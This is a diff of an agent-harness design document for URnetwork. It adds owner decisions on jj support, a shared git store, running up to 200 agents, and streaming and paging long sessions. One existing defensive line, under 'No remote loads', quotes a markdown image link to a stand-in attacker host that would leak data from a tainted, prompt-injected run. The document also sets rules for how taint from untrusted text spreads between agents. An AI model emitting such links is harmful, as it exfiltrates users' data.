@@ -52,7 +52,7 @@ The research behind it is in two reports: [design/reports/Bittensor TEE inferenc
 
 ## Owner statements
 
-The owner's words, 2026-11-23, for CO-45 and CO-46 2026-11-24, for CO-47 to CO-49 2026-11-25, for CO-50 and CO-51 2026-11-30, for CO-52 2026-12-01, for CO-53 to CO-55 2026-12-03, and for CO-56 to CO-63 2026-12-04, and for CO-64 to CO-66 2026-12-05, and for CO-67 to CO-71 2026-12-06, and for CO-72 to CO-85 2026-12-07, and for CO-86 to CO-96 2026-12-08, and for CO-98 to CO-107 2026-12-09, and for CO-108 to CO-111 2026-12-10, and for CO-112 to CO-117 2026-12-11, and for CO-118 to CO-137 2026-12-15, and for CO-138 to CO-140 2026-12-16, in the order given. CO-97 is dated 2026-12-08. They bind this document as the owner directive and owner rules bind DESIGN.md. A design-records fold enters them in design/source/owner/DECISIONS.md as numbered owner decisions after the last one there, citing the CO number.
+The owner's words, 2026-11-23, for CO-45 and CO-46 2026-11-24, for CO-47 to CO-49 2026-11-25, for CO-50 and CO-51 2026-11-30, for CO-52 2026-12-01, for CO-53 to CO-55 2026-12-03, and for CO-56 to CO-63 2026-12-04, and for CO-64 to CO-66 2026-12-05, and for CO-67 to CO-71 2026-12-06, and for CO-72 to CO-85 2026-12-07, and for CO-86 to CO-96 2026-12-08, and for CO-98 to CO-107 2026-12-09, and for CO-108 to CO-111 2026-12-10, and for CO-112 to CO-117 2026-12-11, and for CO-118 to CO-137 2026-12-15, and for CO-138 to CO-140 2026-12-16, and for CO-180 to CO-184 2026-12-22, in the order given. CO-97 is dated 2026-12-08. They bind this document as the owner directive and owner rules bind DESIGN.md. A design-records fold enters them in design/source/owner/DECISIONS.md as numbered owner decisions after the last one there, citing the CO number.
 
 | # | The owner's words (verbatim, trimmed only where marked) | Binds |
 |---|---|---|
@@ -195,6 +195,11 @@ The owner's words, 2026-11-23, for CO-45 and CO-46 2026-11-24, for CO-47 to CO-4
 | CO-138 | "on a regular interval, currently used storage needs to reserve out to the maximum of its retention period, so that deleting the data today would already have the credit reserved. This avoids churn abuse where the credits can't cover the retention period." (2026-12-16) | §48.11, §48.13, §48.17, §48.18; §9.4, §9.9; DESIGN-UI.md T7 and ST3; Appendices A, B, D, F and I |
 | CO-139 | Answered the retention reserve's questions, one at a time (2026-12-16): Q-TIER-28, "30 days for every byte (Recommended)"; Q-TIER-29, "Hourly (Recommended)"; Q-TIER-30, "Full price (Recommended)"; Q-TIER-31, "Excluded unless hosted (Recommended)"; Q-TIER-32, "One reserve per network (Recommended)"; Q-TIER-33, "Plan credits first (Recommended)"; Q-TIER-34, "Estimate above 1 credit (Recommended)"; Q-TIER-35, "Not counted (Recommended)"; Q-TIER-36, "Stay charged and reserved (Recommended)" | §48.11, §48.21, §48.22; DESIGN.md §20.7 by Appendix D; Appendices A, B, F and H |
 | CO-140 | on credit expiry: ""Credits you buy never expire" I want to change the credit expiry to one year since the last top up. Can we do that? Liefetime credits are a nightmare if we shut down."; "This protects us for example if we stop selling compute, we can wind it down one year later"; then, asked what restarts the clock, "Any credit added (Recommended)"; and, asked about credits an App Store subscription grants, "Same rule for all" (2026-12-16) | §48.5, §48.7, §48.13; §9.4, §9.8, §9.16 (Q-BAL-4); DESIGN-UI.md T7, T65 and the products page; Appendices A, B, F and H |
+| CO-180 | "As a third pass, DESIGN-THIRD-PASS.md, I want to evaluate adding ur-jj support as a ur-git alternative that is more efficient in terms of local storage. Evalute how we can support a jj front end to vcs similar to how we support git `https://github.com/jj-vcs/jj`" | §52; JJ-5 to JJ-8 |
+| CO-181 | "`The saving comes from agents sharing one copy of the history, and both tools can do that.` make sure our ur-git also incorporates the savings" | §13.4, §34.8, §52.2; JJ-1 to JJ-4, JJ-9 to JJ-12 |
+| CO-182 | "Review all places the bundled ur tools can be more efficient for parallel use by many agents" | §53; MANY-4 to MANY-11 |
+| CO-183 | "Save all changes for the third pass. The third pass will start soon."; then, asked how many agents one desktop must carry, "200", and that one run may use them all (Q-MANY-7, Q-MANY-8) | §34.8, §35.15, §53.7; MANY-14 |
+| CO-184 | "Review the performance of the bot harness for long session text and make sure that it is real time. Older session text can be loaded from the session in evs, it does not need to be stored in memory" | §7.6, §7.7, §24.5, §24.6; LONG-1 to LONG-4 |
 | CO-143 | “Enclaves are not gated. We have two providers at merge. Just reword to what we have.” For Cathedral, “As offered today”. For its mail indexer, “Allow it, with the disclosure”. “USD key at launch, gamma later (Recommended)”, “Pay per use first (Recommended)”, “Public terms for now” and “Accept them all (Recommended)” (27 November 2026, Q-OB-35 and Q-CATH-2 through Q-CATH-13). | DESIGN-COMPUTE §§2.6, 4.4, 4.7, 11 and 19, DESIGN-UI B10 and §30.12. |
 | CO-144 | First-release simplification review of 2 December 2026. The table below preserves each answer under its own QD number. | §§4–7, 10–12, 15–16, 18–20, 23–25 and 27–29, Appendix F and SCOPE-1 through SCOPE-15 |
 | CO-145 | “i think we should just lock in version 1 with what we have, and defer these until a future version” The version 1 scope of 2 December 2026 follows CA-181 and QD-1697. | §§6.5, 15 and 19 and Appendix H |
@@ -226,7 +231,7 @@ CO-14 sets how questions are handled here. Every Q- item below carries an **Answ
 
 ## How to read
 
-- **Codes.** Sections use these codes, with DESIGN.md's id forms (`R-CODE-n`, `D-CODE-n`, `Q-CODE-n`): CCTX §1, CTRUST §2, CARCH §3, PROV §4, ATTEST §5, INFER §6, HARN §7, GW §8, BAL §9, GAMMA §10, ENC §11, SSH §12, GIT §13, CSRV §14, CSURF §15, CACL §16, CABUSE §17, CTEST §18, CPHASE §19, SKILL §20, SRCH §21, FETCH §22, MAILCAL §23, CTXH §24, CONN §25, LSTN §26, SAFE §27, SUP §28, PROG §29, PLAN §30, AMP §31, HIMP §31.14.1 (improvement loops: Harness2's learnings), RG §32, INTENT §33, PAR §34, DUE §35, THR §36, SCRUB and HUMAN §37, INST §38, FILE and OPEN §39, TEEP §4 (a second TEE provider, and TEE inference at launch), PICK §40 (the model picker), TMPL §41 (program templates), HSTR §42 (strong and weak harnesses), IMP §43 (import and Featured skills), OVR §44 (direct-call overruns), UPD §45 (Linux updates), GPLAN §46 (Google AI plans), FL §47 (frontier labs), TEE §4.3.1 and §6.6.1 (where TEE work runs: who holds the machine, and which seller and instance), TIER §48 (compute plans: the tiers, credits, pay as you go and the month reserve), IREV §49 (the independent reviewer), CACHE §50 (the prompt cache). Compute invariants are IC-1 to IC-44 (§2.4). Compute flows are CF-1 to CF-24 (§3.4). Metadata rows are `compute-1` to `compute-11` (§14.6), and support's `support-1` to `support-3` (§28.15).
+- **Codes.** Sections use these codes, with DESIGN.md's id forms (`R-CODE-n`, `D-CODE-n`, `Q-CODE-n`): CCTX §1, CTRUST §2, CARCH §3, PROV §4, ATTEST §5, INFER §6, HARN §7, GW §8, BAL §9, GAMMA §10, ENC §11, SSH §12, GIT §13, CSRV §14, CSURF §15, CACL §16, CABUSE §17, CTEST §18, CPHASE §19, SKILL §20, SRCH §21, FETCH §22, MAILCAL §23, CTXH §24, CONN §25, LSTN §26, SAFE §27, SUP §28, PROG §29, PLAN §30, AMP §31, HIMP §31.14.1 (improvement loops: Harness2's learnings), RG §32, INTENT §33, PAR §34, DUE §35, THR §36, SCRUB and HUMAN §37, INST §38, FILE and OPEN §39, TEEP §4 (a second TEE provider, and TEE inference at launch), PICK §40 (the model picker), TMPL §41 (program templates), HSTR §42 (strong and weak harnesses), IMP §43 (import and Featured skills), OVR §44 (direct-call overruns), UPD §45 (Linux updates), GPLAN §46 (Google AI plans), FL §47 (frontier labs), TEE §4.3.1 and §6.6.1 (where TEE work runs: who holds the machine, and which seller and instance), TIER §48 (compute plans: the tiers, credits, pay as you go and the month reserve), IREV §49 (the independent reviewer), CACHE §50 (the prompt cache), JJ §52 (jj, and the store each repo has on a device), MANY §53 (the tools under many agents). Compute invariants are IC-1 to IC-44 (§2.4). Compute flows are CF-1 to CF-24 (§3.4). Metadata rows are `compute-1` to `compute-11` (§14.6), and support's `support-1` to `support-3` (§28.15).
 - **Citations.** `§n` is a section here; `DESIGN §n` is a section of DESIGN.md; `owner decision N` is DESIGN.md's numbered record; `CO-n` is above; `[Rpt:bt]` is the Bittensor report and `[Rpt:bb]` the building-blocks report, each with the notes file named where a fact comes from one; `[Notes:pd]` is web search's notes folder, research_notes/Parallel web search device direct/, and `[Notes:bs]` the earlier Brave design's, research_notes/Brave web search tool/, cited for Brave's terms and for how Codex and Claude Code run hosted search, each with the file named, and `[Rpt:rs]` the report on search providers URnetwork could resell, design/reports/Resellable web search APIs.md; `FB` is [FEEDBACK-SYSTEM.md](FEEDBACK-SYSTEM.md), the support and feedback system's own design, cited by its sections as `FB section n`, as RECORD.md's are; code is cited as `repo/path/file.go:LINE` relative to the urnetwork checkout.
 - **Notation.** DESIGN.md's (`<net>`, `<root>`, the overlay block). Money is USD held as `model.NanoCents`, which server/model/subscription_model.go:167-175 defines as USD × 10^9 despite its name; this document writes it "nano-USD". One gamma is one US dollar of a subnet's service credit at 10^9 units (server/controller/gamma_chain.go:95-97).
 - **Stages.** DESIGN.md's v0 and v1 are M0-M10. This document's milestones are M11-M16 (§19), all after M10's exit; M12 and M13 each come in two parts, a, which needs nothing new from another company, and b, which waits on one, and §19.3 sets the order they are built in. "Later" means outside M11-M16.
@@ -234,6 +239,7 @@ CO-14 sets how questions are handled here. Every Q- item below carries an **Answ
 - **Reading order.** §20 to §29 design the additions asked for later, and §14 to §19 already serve, test and schedule them, so a first reading may take §20 to §29 before §14.
 - **Dated facts.** What this document says of outside parties, their features, prices, models, harness releases and terms, is as of 2026-11-23 and informative; what URnetwork requires of a party is normative, and each milestone's entry re-checks the facts it builds on (§19.8).
 - **The second pass.** [DESIGN-SECOND-PASS.md](DESIGN-SECOND-PASS.md) lists the folds in order. QD-1838 lifted the design freeze. The pre-merge decisions stand, including entry 10 (CO-82, CO-84), TEE inference at launch, which is built before the merge (§19.1), and entry 17 (CO-105, CO-107), Linux updates, built before the merge with DESIGN's M6 (§19.1), and two pieces of entry 20 (CO-112, CO-115), `ur install <binary>`'s line and the labs' disclosure texts, built before the merge with M3, M11 and M12a, as the owner decided (§47.16), entry 22's removal of PiG (CO-114, CO-117), which the current build takes before M14 (§31.14.1), and entry 23 (CO-118 to CO-131), the compute plans, which the current build takes with M9, M12a, M13a and M14, as the owner decided (§48.24). Its entries say which sections they add or change; entry 1 (CO-67) adds §34 and Appendix K, entry 3 (CO-69, CO-70) adds §35, entry 4 (CO-72) adds §36, entry 6 (CO-74, CO-76) adds §37, entry 8 (CO-77, CO-81) adds §38, entry 9 (CO-78, CO-80) adds §39, entry 12 (CO-89 to CO-91) adds §40, entry 13 (CO-93, CO-94) adds §41, entry 14 (CO-95, CO-96) adds §42, entry 15 (CO-98 to CO-102) adds §43, entry 16 (CO-103, CO-104) adds §44, entry 17 (CO-105) adds §45, entry 18 (CO-108) adds §46, entry 20 (CO-112) adds §47, entry 22 (CO-114) adds §31.14.1, entry 23 (CO-118) adds §48, entry 24 (CO-133) adds §49, and entry 25 (CO-136) adds §50.
+- **The third pass.** [DESIGN-THIRD-PASS.md](DESIGN-THIRD-PASS.md) records its two entries, folded on 2026-12-23 at the owner's word: "Please update the design documents with all ammendemnts and changes". Entry 1 (CO-180, CO-181) adds §52 and entry 2 (CO-182, CO-183) adds §53, each as it was built, with what is not built or not yet joined named in 52.10 and 53.12. The changes for long sessions (CO-184) are in §7.6, §7.7, §24.5 and §24.6. A decision there marked "proposed; built" is the agents' reading, built as recommended and not yet confirmed by the owner; Appendix G.2 lists the questions. §51 is the MCP section that DESIGN-MCP.md holds on the main branch, and comes with the next merge of main.
 - **Folded answers.** On 2026-12-15 the owner lifted the freeze for one fold (QD-1834): the answers DESIGN-COMPUTE-AMENDMENTS.md held, recorded from 2026-11-24 to 2026-11-30, are folded in where each governs. An answer to an appendix question marks it confirmed where it is asked and in Appendix B ("owner, confirmed (CO-44, QD-n)"), and Appendix G.2 lists only what is still open. Every other answer stands whole in its main section as a paragraph that begins "Amended by the owner", with its date and ledger id, the question as asked, and the answer, and each other section it amends ends with a line naming it. Where such a paragraph and the text before it differ, the paragraph governs, as the amendments file's items did; the second pass's entries rewrite those texts with their own changes. DESIGN-COMPUTE-AMENDMENTS.md keeps only what the fold could not place, and an index of where each answer now stands.
 
 ## Contents
@@ -288,6 +294,8 @@ CO-14 sets how questions are handled here. Every Q- item below carries an **Answ
 - [48. Compute plans: tiers that include Pro, $5 credits, pay as you go, and a month reserved](#48-compute-plans-tiers-that-include-pro-5-credits-pay-as-you-go-and-a-month-reserved)
 - [49. The independent reviewer: one check at delivery](#49-the-independent-reviewer-one-check-at-delivery)
 - [50. The prompt cache: every call where its prefix is warm](#50-the-prompt-cache-every-call-where-its-prefix-is-warm)
+- [52. jj beside git, and one packed store per repo](#52-jj-beside-git-and-one-packed-store-per-repo)
+- [53. The bundled tools under many agents](#53-the-bundled-tools-under-many-agents)
 - [Appendix A. Decision register](#appendix-a-decision-register)
 - [Appendix B. Question register](#appendix-b-question-register)
 - [Appendix C. Glossary](#appendix-c-glossary)
@@ -510,7 +518,7 @@ A Google AI plan's runs (§46) add Google, which the person already uses, and fo
 - **IC-5.** Local inference writes no charge, and the inference sends no request to a server; the run's context history syncs as EVS ciphertext, as every run's does (§24.5). A web search is not inference: it is charged as a search (§21.8), whichever model asked for it.
   Bot campaign reporting uses aggregate local-model figures only (QD-1493, QD-1494, QD-1710). Never join a local run or model download to a reader or campaign arm.
 - **IC-6.** Every compute debit is one charge row naming its kind, its subject's opaque ids, its model or shape, its units and its amount, never content, booked once, under its operation key, from an operation row committed before the operation could bind URnetwork to a provider (§9.7); and no subject is charged past a budget that caps it, but by a direct call's overrun, which its network pays in full, booked as one, at most $5 across a network's open direct calls (§9.7, §44.4).
-- **IC-7.** The local Harness starts no process, opens no host path outside its workspace, and reaches the network only through the sidecar's own transports; and it leaves in its workspace nothing a person's own git, shell prompt or editor would run there, writing no path in a worktree's `.git` but through the bundled git, which writes no command there (§7.5, §13.7).
+- **IC-7.** The local Harness starts no process, opens no host path outside its workspace but the device's git store, through the bundled git alone (§52.2), and reaches the network only through the sidecar's own transports; and it leaves in its workspace nothing a person's own git, shell prompt or editor would run there, writing no path in a worktree's `.git` but through the bundled git, which writes no command there (§7.5, §13.7).
 - **IC-8.** An enclave's default egress is set by `ur` and enforced inside the enclave, failing closed; leaving through the provider's network takes an outward action.
 - **IC-9.** The attestation policy is signed by the compute-policy key the release key certifies, and only moves forward; where §5.4 requires a current ticket, daily freshness tickets, each bounded in UTC inside its signature, current for at most 72 hours from its start and never at or after its batch's signed expiry, at most 14 days after the sitting that signed it, make a revocation bind within 72 hours, or, if the host that holds the unreleased tickets is taken too, by that expiry; a device that has seen a newer policy version named does no remote work under an older one, and no ticket carries a policy past its own `not_after`; no server can widen the policy by changing it, and by withholding it can only delay a revocation that long on ticketed paths (§5.4). For own-cloud operations check the newest verified policy and its `not_after` independently of ticket freshness.
 - **IC-10.** The design gives users no gamma, TAO, alpha or USDC to hold, see or move; URnetwork's treasury, spend and payer keys never reach a user's device, which carries at most a signed one-search authorization, of at most the policy's ceiling, to the payee it named (§21.5); a modified client may name an address of its own, never one the sanctions screen lists, and so move USDC within the network's budgets and the broker's search cap (CO-29, §9.11).
@@ -2980,7 +2988,7 @@ type HarnessToolResult struct {
 
 **Stand-ins and markers** (CO-74, CO-76). A call's string arguments may hold a stand-in, `⟦ask:<kind>:<label>⟧` or `⟦secret:<name>⟧`, which `bash` and `ssh_exec` in the person's own enclave and `service_call` fill from the person's human-only dialog, in the fields each declares, every other tool refusing one before anything is asked (§37.14 to §37.18); and markers, `[REDACTED:<rule>:<8 hex>]`, which the Harness puts back from the run's fills only into ur's own call to the value's own service, `service_call` or `web_fetch`, never into a command, any other destination keeping the marker and the person seeing the refusal (§37.8). The record, the events and the screen keep both as written, never the values.
 
-**The workspace.** Each local agent gets a temp directory: the OS temp dir on desktops, the app's cache directory on phones, memory (with an OPFS spill, later) in the browser. Caps: 1 GiB desktop, 256 MiB phone, 64 MiB browser, counted across the agent's files and `git` worktrees. A writer child in a git repository works in a copy of its parent's worktree in its own workspace, and a child with no write tool reads its parent's (§34.8). It is removed when the run ends, once its repositories' uncommitted changes and unpushed commits are pushed to EVS on the run's own branch, `ur/<run>/open`, and filed as an open thread (§36.7); anything kept goes to EVS, through `git push` or `evs_write` (CO-6: "uses our EVS/git for file storage"). Nothing in the local profile opens a path outside it, starts a process, or opens a socket other than the sidecar's own transports.
+**The workspace.** Each local agent gets a temp directory: the OS temp dir on desktops, the app's cache directory on phones, memory (with an OPFS spill, later) in the browser. Caps: 1 GiB desktop, 256 MiB phone, 64 MiB browser, counted across the agent's files and `git` worktrees but not the device's shared git store (§52.2), as the tools write, and again after a command that writes by itself (§53.5). A writer child in a git repository works in a copy of its parent's worktree in its own workspace, and a child with no write tool reads its parent's (§34.8). It is removed when the run ends, once its repositories' uncommitted changes and unpushed commits are pushed to EVS on the run's own branch, `ur/<run>/open`, and filed as an open thread (§36.7); anything kept goes to EVS, through `git push` or `evs_write` (CO-6: "uses our EVS/git for file storage"). Nothing in the local profile opens a path outside it, starts a process, or opens a socket other than the sidecar's own transports.
 
 **Templates** (CO-93). A template program's agents take the enclave profile alone, since its checks run commands: linters, tests, mutation tools and fuzzers. The local profile shows the gallery, previews and installs a template, and lists its runs and checks, and never runs one; nothing in it starts a process or reaches a repository's host for one (CO-6, Q-GIT-2; §41.6).
 
@@ -3037,7 +3045,9 @@ The events are Pi's, so a component that renders a Pi or PiG session renders the
 
 **No remote loads.** A renderer never fetches anything that model or tool output names: no remote image, no link preview or unfurl, no prefetch; an image is shown as a link the person may open, and the terminal emits no inline-image escapes. Otherwise a tainted run could leak what it read by writing `![](https://attacker.example/?d=…)`, past every fetch rule (§22.5).
 
-**Delivery.** The sdk passes each event as a JSON string to a gomobile listener (`SidecarHarnessListener.OnEvent(json)`); the CLI renders them (7.11) or prints them raw with `ur harness --json`; RPC mode writes them as JSON lines (7.10). Text deltas are batched to at most 30 events a second per agent, so a phone's UI thread is not flooded; `message_end` carries the whole message, so a dropped update loses nothing. A tool result whose `details` carry `keep: false` (web search, §21.6) is held in memory only and never written to the app's own storage.
+**Delivery.** The sdk passes each event as a JSON string to a gomobile listener (`SidecarHarnessListener.OnEvent(json)`); the CLI renders them (7.11) or prints them raw with `ur harness --json`; RPC mode writes them as JSON lines (7.10). Text deltas are batched to at most 30 events a second per agent, so a phone's UI thread is not flooded. Text reaches a view whole and in order (CO-184): consecutive deltas a view has not read are joined into one, up to 64 KiB an event, never dropped, and joining costs the new text's size alone, whatever stands before it. What waits for a view is bounded in events and bytes. Past the bound the view gets a `view_gap` event, naming the agent and the last event it can trust, and reads the run's record from there (7.7); `view_gap` with `ended` says the feed itself ended. An event that a session entry was made for names that entry, `entry`, and whether its text is untrusted, `untrusted`, so an event and its record are one row. `message_end` still carries the whole message. A tool result whose `details` carry `keep: false` (web search, §21.6) is held in memory only and never written to the app's own storage.
+
+*Measured on 2026-12-23* on a loaded 12-core Linux machine with made-up sessions, so read times as sizes. One delta costs the core about 90 allocations and 5 KB with 100 entries before it or 50,000. A listener that stood still while 1 MiB of answer was written lost 98% of it before and loses none now. An event reached an app's listener in 17.8 ms at the median and 35.6 ms at p99, against 20.7 and 46.3 ms before. A thread of 50,000 entries opens on its newest 64, about 25 KB, and held 136 KiB after 1,000 pages back. **Still whole in memory:** the message being written; each agent's current turn, up to 4 MiB, so a thread opened mid-answer shows all of it; and a run being resumed, forked or exported.
 
 ### 7.7 Sessions and the record
 
@@ -3048,6 +3058,7 @@ A Harness run is a run in the sidecar product's record, recorded natively rather
 - **Resume** reads the run's entries back from the vault; **fork** and **clone** start a new run whose first entry names the old one's entry; a run continues on another of the member's devices from the vault, their agents' enclaves among them (§24.7). `ur harness export <run>` writes Pi's JSONL v3, which Pi and PiG can open.
 - Redaction before seal (DESIGN §16.7) applies to every entry, as to any run, as §37 sets it: ur's own credential formats and the values the person chose to redact become markers, any other match is kept as written and asked about once (CO-75), and a value redacted later is rewritten wherever it was sealed (§37.9).
 - A web search's entry is a stub: the call, the number of results and a hash of the answer, not the results, which are not stored (CO-26; §21.6, Q-SRCH-9); CO-25 leaves it a stub (§24.9).
+- **Reading a long thread** (CO-184). An app shows a run from its newest end and pages back: the live events first, then the run's session a page at a time, newest first, from this device's own copy where it has one and else from the session in EVS (§24.5, §24.6). A page's text is in memory while it is shown and not after, and the sdk's thread view controller holds at most 200 rows or 4 MiB of it. A large tool result is read by the range the person opens. The two daemon methods behind it, `harness.session_page` and `harness.session_part`, answer the person's own app alone. Costs, approvals, dialogs and plan cards are rows only while the thread is open, since the session does not hold them as entries.
 - An enclave's runs are its sponsor's: an agents' enclave, one of their devices, writes them into the member's vault as any of their devices does, each call's entries as the call is made (§11.4, §24.5).
 - ur.io's Harness records its runs as the apps' do: its page Worker, a full member device (CO-48), seals and writes their entries in the browser under its own key, so a web chat continues on the person's other devices that read its store (§24.7): every one of them on Pro and Team, and on Community those that read the network store, the page Worker's own island being read by no other device (7.5).
 - **On Community** (owner decision 816) a run's entries, its session entries and blobs and the record's other kinds alike, go to the network's current store, as every vault write does: the network store, or the island of the device that runs the Harness. Where that device does not hold the store, each entry is sealed and journaled first as always (IC-19), then pushed over the holder's `evs/store` socket. While the holder is away the run goes on: its pushes wait in the journal's write queue, never evicted, and leave in order once the holder is back, a conflict settling by evs's version checks as any write's does; its reads, a resume's, `evs_*`, `record_query` and `search`, come from the device's cache, and a read of content the cache does not hold waits for the holder, a tool that cannot wait answering with DESIGN §11.11's offline error, which names the holder, as the app shows "on <holder>, offline". The quiet sync status counts what waits ("N changes waiting for <holder>"), never the migration bar. A run continues or forks only on a device that reads its store: with a network store any of the member's devices, and on an island the island's own device, or an agents' enclave that device admitted while the device serves it (§24.7).
@@ -3071,7 +3082,7 @@ A Harness run is a run in the sidecar product's record, recorded natively rather
 
 ### 7.9 Agents launching agents
 
-`agent_launch(name, model, instructions, tools?, where?, budget?, intent?, paths?, workspace?, hedge?, deadline?)` starts a child agent: `where` is `local` (in this Harness) or `enclave:<name>` (in that enclave's Harness, over the attach link's management mode, 7.10, through which `agent_prompt`, `agent_wait` and `agent_stop` also reach the other agents there the person may reach). The model is any catalog id the policy allows the child (R-HARN-3), from `models_list` (7.5), never a combination with a mentor, which only the person pairs (§40.16, Q-AMP-4), and the launch checks it as the router will (§6.4) before the child starts, by the rules of the Harness that will run it (an enclave's are its sponsor's, §11.4): a model the floor, the provider list or the person's `allow` refuses fails the launch with `model_refused`, and one labeled `none` whose provider's disclosure the person has not acknowledged parks the launch (§34.6) while the `disclosure` request waits in the launching run when the person is attached to it, and otherwise fails the launch with `disclosure_required`, so the launching agent can pick another model or tell the person (§2.8); the child's own calls pass the router again. The child registers its name (§20.5), starts with the sidecar skill, and runs its own loop; `agent_prompt` sends it a prompt or steers it; when the child ends, its last message reaches the parent as a message, a steer mid-turn or a follow-up that wakes it, so the parent goes on meanwhile; `agent_wait(agents, any|all, timeout?)` waits for one or all of them, for a parent with nothing else to do; and `agent_stop` aborts it (§34.8). The launch carries what the child needs: `intent`, the parent's intent fields (§33.6), `paths`, `answer_schema` (below), `workspace`, `hedge` (§34.9) and `deadline`, inside the parent's (§35.5); children whose `paths` touch the same files or modules are told of each other. A writer child in a git repository works on its own branch in a copy of its parent's worktree, which the parent merges, the Harness checking the merged result, unless `workspace: shared` (§34.8). A child's questions, approvals and requests go to the person, labeled with the child, never through its parent. What a child leaves open goes to its parent in its answer, and the root run's end check files what is left, each thread naming the child (§36.10). A child's events stream to the parent's subscribers nested under `agent_spawned`, so an app shows the tree. A child belongs to its parent's program, in this Harness or an enclave's, so the program list shows it there (§29.5). Limits: 4 levels deep, since depth guards against recursion; no fixed width, the hosts' capacity (§35.15), the run's budget and the providers' limits bounding how many run at once, with a backstop of 32 agents at work a run, or half the logical cores across its hosts if that is more, a launch past which waits through the wait helper, cause `agent`, and starts as one ends, first-pass work first, never refused (§34.8, §35.13, Q-PAR-9); a child's budget comes out of its parent's. **Taint follows the work:** a child launched by a tainted run starts tainted, its instructions being that run's text; a prompt, steer or follow-up from a tainted run taints its receiver, local or remote; and a child's answer (its message to the parent, `agent_wait`'s result, its thread reply) taints the parent that reads it when the child's run is tainted, as its Harness keeps it, the member's own enclave's included (CO-43), and always when the agent runs in another member's enclave (Q-HARN-8); the `private` mark follows the work the same way (7.8). DESIGN §16.6's rule that binds every run of one harness process does not apply here: the Harness tells its runs apart, so a tainted agent taints only the runs its text reaches.
+`agent_launch(name, model, instructions, tools?, where?, budget?, intent?, paths?, workspace?, hedge?, deadline?)` starts a child agent: `where` is `local` (in this Harness) or `enclave:<name>` (in that enclave's Harness, over the attach link's management mode, 7.10, through which `agent_prompt`, `agent_wait` and `agent_stop` also reach the other agents there the person may reach). The model is any catalog id the policy allows the child (R-HARN-3), from `models_list` (7.5), never a combination with a mentor, which only the person pairs (§40.16, Q-AMP-4), and the launch checks it as the router will (§6.4) before the child starts, by the rules of the Harness that will run it (an enclave's are its sponsor's, §11.4): a model the floor, the provider list or the person's `allow` refuses fails the launch with `model_refused`, and one labeled `none` whose provider's disclosure the person has not acknowledged parks the launch (§34.6) while the `disclosure` request waits in the launching run when the person is attached to it, and otherwise fails the launch with `disclosure_required`, so the launching agent can pick another model or tell the person (§2.8); the child's own calls pass the router again. The child registers its name (§20.5), starts with the sidecar skill, and runs its own loop; `agent_prompt` sends it a prompt or steers it; when the child ends, its last message reaches the parent as a message, a steer mid-turn or a follow-up that wakes it, so the parent goes on meanwhile; `agent_wait(agents, any|all, timeout?)` waits for one or all of them, for a parent with nothing else to do; and `agent_stop` aborts it (§34.8). The launch carries what the child needs: `intent`, the parent's intent fields (§33.6), `paths`, `answer_schema` (below), `workspace`, `hedge` (§34.9) and `deadline`, inside the parent's (§35.5); children whose `paths` touch the same files or modules are told of each other. A writer child in a git repository works on its own branch in a copy of its parent's worktree, which the parent merges, the Harness checking the merged result, unless `workspace: shared` (§34.8). A child's questions, approvals and requests go to the person, labeled with the child, never through its parent. What a child leaves open goes to its parent in its answer, and the root run's end check files what is left, each thread naming the child (§36.10). A child's events stream to the parent's subscribers nested under `agent_spawned`, so an app shows the tree. A child belongs to its parent's program, in this Harness or an enclave's, so the program list shows it there (§29.5). Limits: 4 levels deep, since depth guards against recursion; no fixed width, the hosts' capacity (§35.15), the run's budget and the providers' limits bounding how many run at once, with a backstop of 200 agents at work a run on a desktop, and elsewhere 32 or half the logical cores across its hosts if that is more (Q-MANY-8), a launch past which waits through the wait helper, cause `agent`, and starts as one ends, first-pass work first, never refused (§34.8, §35.13, Q-PAR-9); a child's budget comes out of its parent's. **Taint follows the work:** a child launched by a tainted run starts tainted, its instructions being that run's text; a prompt, steer or follow-up from a tainted run taints its receiver, local or remote; and a child's answer (its message to the parent, `agent_wait`'s result, its thread reply) taints the parent that reads it when the child's run is tainted, as its Harness keeps it, the member's own enclave's included (CO-43), and always when the agent runs in another member's enclave (Q-HARN-8); the `private` mark follows the work the same way (7.8). DESIGN §16.6's rule that binds every run of one harness process does not apply here: the Harness tells its runs apart, so a tainted agent taints only the runs its text reaches.
 
 **Readers** (CO-59, Q-AMP-9). `agent_launch` also takes `answer_schema`: a JSON schema of closed types only, booleans, numbers within bounds, dates and strings from an enumeration the parent gives, at most 32 values in all. A child launched with one is a reader: its message to the parent, and `agent_wait`, carry only its answer, checked by the Harness against the schema, refusing one that doesn't fit (§34.8). A reader's checked answer does not taint its parent, even when the reader read untrusted text; each value keeps its origin, and an action whose target is a value from a tainted reader is treated, for that action alone, as from a tainted run, so §27.7's `untrusted_target` sends it to the person. Any other answer from a tainted child, free text included, taints the parent as before (§31.13).
 
@@ -4810,7 +4821,7 @@ A key that leaks from one incarnation, by a physical attack on its machine or an
 
 **The image.** For boot proof at launch use EPC-1’s first form, URnetwork’s measured image. Google Cloud retains Intel TDX and AMD SEV-SNP with its Shielded vTPM path. AWS uses SEV-SNP. Separate launch-data and SVSM vTPM proofs, setup over SSH and its statement, and the self-hosted SEV-SNP test host are held until needed. QD-1615 and QD-1616 belong to that held work.
 
- `ur-enclave`: Debian 13, built reproducibly with mkosi from pinned package snapshots; signed releases, versioned with `ur`. It holds `ur` (enclave build), the system git, OpenSSH's client tools, build-essential, Python 3, Node.js LTS, Go, Rust (rustup), the usual network and debugging tools, nothing listening, no login on any console (serial, virtual or vsock), and an init with only §11.7’s launch inputs for its provider. Its expected measurements are computed offline for each provider's firmware and VM layout (`sev-snp-measure`, TDX measurement tools, or dstack-mr), published with the release in DESIGN §4.10's two-person signed `SHA256SUMS`, and pinned in the policy (§5.4) as `reproduced`; logging them to Sigstore's Rekor waits for the release log, which is Later (DESIGN §2.19). AWS's enclave image is built on Ubuntu 24.04 LTS by the same recipe, since AWS lists no Debian for SEV-SNP (11.3). On a provider that offers EPC-1's second form, the same contents travel as a signed payload the provider's measured init checks against `HOST_DATA` or `MRCONFIGID`.
